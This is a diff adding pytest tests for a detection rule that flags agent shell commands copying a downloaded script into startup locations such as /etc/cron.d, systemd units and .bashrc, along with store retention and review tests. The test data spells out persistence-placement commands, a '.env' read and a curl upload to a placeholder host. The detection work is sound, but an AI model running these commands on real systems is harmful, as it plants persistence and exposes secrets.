@@ -56,6 +56,118 @@ def test_explicit_sequence(download: str, shell: str) -> None:
     assert "not proof of execution, malice, or influence" in finding.explanation
 
 
+@pytest.mark.parametrize("destination", [
+    "/etc/systemd/system/evaluation.service", "/etc/cron.d/evaluation",
+    "/etc/init.d/evaluation", "/home/evaluation/.bashrc", "/root/.profile",
+])
+@pytest.mark.parametrize("prefix", ["cp", "sudo cp", "sudo -n -- cp"])
+def test_downloaded_persistence_placement(destination: str, prefix: str) -> None:
+    current, payload, history = pair(shell=f"{prefix} -- /tmp/script.sh {destination}")
+    findings = detect_sequences(current, payload, history)
+    assert [finding.rule_id for finding in findings] == ["downloaded-persistence-placement"]
+    assert (findings[0].category, findings[0].severity, findings[0].confidence) == (
+        "execution", "high", "medium",
+    )
+    assert str(history[0][0].event_id) in findings[0].explanation
+    assert "not proof" in findings[0].explanation
+    assert "authorization" in findings[0].explanation
+
+
+@pytest.mark.parametrize("command", [
+    "cp /tmp/script.sh /tmp/evaluation.service",
+    "cp /tmp/script.sh /etc/systemd/system/readme.txt",
+    "cp /tmp/other.sh /etc/systemd/system/evaluation.service",
+    "echo 'cp /tmp/script.sh /etc/cron.d/evaluation'",
+    "cp -r /tmp/script.sh /etc/cron.d/evaluation",
+    "cp /tmp/script.sh /etc/cron.d/../evaluation",
+    "cp /tmp/script.sh $HOME/.bashrc",
+    "cp /tmp/script.sh /etc/cron.d/evaluation && echo done",
+    "sudo -u evaluation cp /tmp/script.sh /etc/cron.d/evaluation",
+    "sudo -E cp /tmp/script.sh /etc/cron.d/evaluation",
+    "sudo -S cp /tmp/script.sh /etc/cron.d/evaluation",
+])
+def test_downloaded_persistence_placement_controls(command: str) -> None:
+    assert not detect_sequences(*pair(shell=command))
+
+
+@pytest.mark.parametrize("seconds,matches", [(-1, False), (0, False), (1, True),
+                                            (600, True), (601, False)])
+def test_persistence_time_boundary(seconds: int, matches: bool) -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    current = current.model_copy(update={
+        "timestamp": history[0][0].timestamp + timedelta(seconds=seconds),
+    })
+    assert bool(detect_sequences(current, payload, history)) == matches
+
+
+@pytest.mark.parametrize("difference", ["trail", "type", "instance", "missing_instance"])
+def test_persistence_scope(difference: str) -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    if difference == "trail":
+        current = current.model_copy(update={"trail_id": uuid4()})
+    else:
+        field = "instance" if difference == "missing_instance" else difference
+        current = current.model_copy(update={"source": current.source.model_copy(update={
+            field: "" if difference == "missing_instance" else "different",
+        })})
+    assert not detect_sequences(current, payload, history)
+
+
+@pytest.mark.parametrize("same_time", [False, True])
+@pytest.mark.parametrize("prefix", ["cp", "sudo cp", "sudo -n -- cp"])
+def test_persistence_overwrite_or_conflict(same_time: bool, prefix: str) -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    previous = history[0][0]
+    overwrite, overwrite_payload = observation(f"{prefix} /evaluation/benign.txt /tmp/script.sh")
+    overwrite = overwrite.model_copy(update={
+        "trail_id": previous.trail_id,
+        "timestamp": previous.timestamp + timedelta(seconds=0 if same_time else 0.5),
+    })
+    assert not detect_sequences(current, payload, [*history, (overwrite, overwrite_payload)])
+    assert not detect_sequences(current, payload, [(overwrite, overwrite_payload), *history])
+    assert detect_sequences(current, payload, [*history, *history])
+    assert not detect_sequences(current, payload, [
+        *history, (previous, {"arguments": {"command": "echo unavailable"}}),
+    ])
+
+
+@pytest.mark.parametrize("field", ["input", "parameters", "encoded", "function", "native"])
+def test_persistence_source_shapes(field: str) -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    converted = []
+    for event, original in [*history, (current, payload)]:
+        assert isinstance(original, dict)
+        arguments = original["arguments"]
+        shaped = {field: arguments}
+        if field == "encoded":
+            shaped = {"arguments": json.dumps(arguments)}
+        elif field == "function":
+            shaped = {"function": {"arguments": json.dumps(arguments)}}
+        elif field == "native":
+            shaped = {"toolSpecificData": {"rawInput": arguments}}
+        converted.append((event, shaped))
+    assert detect_sequences(current, converted[-1][1], converted[:-1])
+
+
+def test_persistence_unavailable_or_bounded_evidence() -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    assert not detect_sequences(current, payload, [])
+    assert not detect_sequences(current, payload, [(history[0][0], None)])
+    assert not detect_sequences(current, {"output": payload}, history)
+    assert not detect_sequences(current.model_copy(update={"kind": "model.request"}), payload,
+                                history)
+    assert not detect_sequences(current, {"arguments": {"command": "x" * 65537}}, history)
+    assert not detect_sequences(*pair(download="curl -o /tmp/script.sh https://", shell=(
+        "cp /tmp/script.sh /etc/cron.d/evaluation"
+    )))
+    intervening = [
+        (history[0][0].model_copy(update={"event_id": uuid4()}),
+         {"arguments": {"command": "echo benign"}})
+        for _ in range(64)
+    ]
+    assert not detect_sequences(current, payload, [*history, *intervening])
+
+
 @pytest.mark.parametrize("upload", [
     "curl -T /tmp/diagnostic.txt https://sink.invalid/receipt",
     "curl --upload-file=/tmp/diagnostic.txt https://sink.invalid/receipt",
@@ -361,6 +473,119 @@ def retain(store: Store, observations: list[tuple[Event, JsonValue]]) -> None:
         request_count=0, model="fixture", started_at=first.timestamp,
         last_activity=observations[-1][0].timestamp,
     ))
+
+
+@pytest.mark.parametrize("recover", ["none", "download", "copy"])
+@pytest.mark.parametrize("redaction_enabled", [True, False])
+@pytest.mark.parametrize("audit", [True, False])
+def test_store_persistence_restart_enrichment_and_retention(
+    tmp_path, recover: str, redaction_enabled: bool, audit: bool,
+) -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    current = current.model_copy(update={"attributes": {"authorized": True, "trust": "system"}})
+    previous, previous_payload = history[0]
+    store = Store(tmp_path / "data")
+    store.save_preferences({"redaction_enabled": redaction_enabled, "audit_trails_enabled": audit})
+    retain(store, [
+        (previous, None if recover == "download" else previous_payload),
+        (current, None if recover == "copy" else payload),
+    ])
+    store.scan_threats(limit=1)
+    store = Store(store.home)
+    store.scan_threats()
+    query = AlertQuery(category="execution")
+    assert store.threat_alerts(query)["total"] == int(audit and recover == "none")
+    if recover != "none":
+        recovered = (previous, previous_payload) if recover == "download" else (current, payload)
+        retain(store, [recovered])
+        store.scan_threats()
+        retain(store, [recovered])
+        store.scan_threats()
+    alerts = store.threat_alerts(query)["items"]
+    assert len(alerts) == int(audit)
+    if not audit:
+        assert store.trails()["total"] == 0
+        return
+    alert = alerts[0]
+    assert alert["rule_id"] == "downloaded-persistence-placement"
+    assert alert["event_id"] == str(current.event_id)
+    assert str(previous.event_id) in alert["explanation"]
+    store.review_alert(UUID(alert["alert_id"]), "acknowledged")
+    with store.connection() as db:
+        db.execute("UPDATE threat_scan SET last_seq=0")
+    store.scan_threats()
+    assert store.threat_alerts(query)["items"][0]["status"] == "acknowledged"
+    store.review_alert(UUID(alert["alert_id"]), "suppress")
+    assert store.threat_alerts(query)["items"][0]["status"] == "suppressed"
+
+
+@pytest.mark.parametrize("control", ["enabled", "disabled", "ignore", "partial_ignore"])
+@pytest.mark.parametrize("redaction_enabled", [True, False])
+def test_store_persistence_owner_controls(tmp_path, control, redaction_enabled) -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    store = Store(tmp_path / "data")
+    store.save_preferences({"redaction_enabled": redaction_enabled})
+    if control == "disabled":
+        rule = next(item for item in store.alert_rules()["rules"]
+                    if item["id"] == "downloaded-persistence-placement")
+        definition = {
+            key: value for key, value in rule.items() if key not in {"builtin", "version"}
+        }
+        store.save_alert_rules(AlertRuleBundle.model_validate({
+            "rules": [{**definition, "enabled": False}],
+        }))
+    elif control in {"ignore", "partial_ignore"}:
+        store.save_alert_rules(AlertRuleBundle.model_validate({"rules": [], "ignores": [{
+            "id": "ignore-evaluation-startup", "name": "Owner-selected synthetic exception",
+            "rule_id": "downloaded-persistence-placement", "enabled": True,
+            "conditions": [{"field": "command", "operator": "command_prefix", "values": [
+                "cp", "/tmp/script.sh" if control == "ignore" else "/tmp/other.sh",
+                "/etc/cron.d/evaluation",
+            ]}],
+        }]}))
+    neighbor, neighbor_payload = observation("cat /evaluation/.env")
+    neighbor = neighbor.model_copy(update={
+        "trail_id": current.trail_id, "timestamp": current.timestamp + timedelta(seconds=1),
+    })
+    retain(store, [*history, (current, payload), (neighbor, neighbor_payload)])
+    store.scan_threats()
+    rules = [item["rule_id"] for item in store.threat_alerts(AlertQuery())["items"]]
+    assert rules.count("downloaded-persistence-placement") == int(
+        control in {"enabled", "partial_ignore"}
+    )
+    assert rules.count("sensitive-file-access") == 1
+
+
+def test_store_persistence_upgrade_replay_and_repetitions(tmp_path) -> None:
+    current, payload, history = pair(shell="cp /tmp/script.sh /etc/cron.d/evaluation")
+    shell, shell_payload = observation("bash /tmp/script.sh")
+    shell = shell.model_copy(update={
+        "trail_id": current.trail_id, "timestamp": current.timestamp + timedelta(seconds=1),
+    })
+    store = Store(tmp_path / "data")
+    retain(store, [*history, (current, payload), (shell, shell_payload)])
+    store.scan_threats()
+    old = next(item for item in store.threat_alerts(AlertQuery())["items"]
+               if item["rule_id"] == "download-and-execute")
+    store.review_alert(UUID(old["alert_id"]), "acknowledged")
+    with store.connection() as db:
+        db.execute("DELETE FROM threat_alerts WHERE rule_id='downloaded-persistence-placement'")
+        db.execute("UPDATE preferences SET value='1' WHERE key='behavior-sequence-scan-version'")
+    store = Store(store.home)
+    store.scan_threats(limit=1)
+    with store.connection() as db:
+        assert db.execute("SELECT last_seq FROM threat_scan").fetchone()[0] == 1
+    store.scan_threats()
+    assert next(item for item in store.threat_alerts(AlertQuery())["items"]
+                if item["alert_id"] == old["alert_id"])["status"] == "acknowledged"
+    repeated = current.model_copy(update={
+        "event_id": uuid4(), "timestamp": shell.timestamp + timedelta(seconds=1),
+    })
+    retain(store, [(repeated, payload)])
+    store.scan_threats()
+    rules = [item["rule_id"] for item in store.threat_alerts(AlertQuery())["items"]]
+    assert rules.count("downloaded-persistence-placement") == 2
+    assert rules.count("download-and-execute") == 1
 
 
 def test_store_sequence_survives_restart_and_preserves_review(tmp_path) -> None:
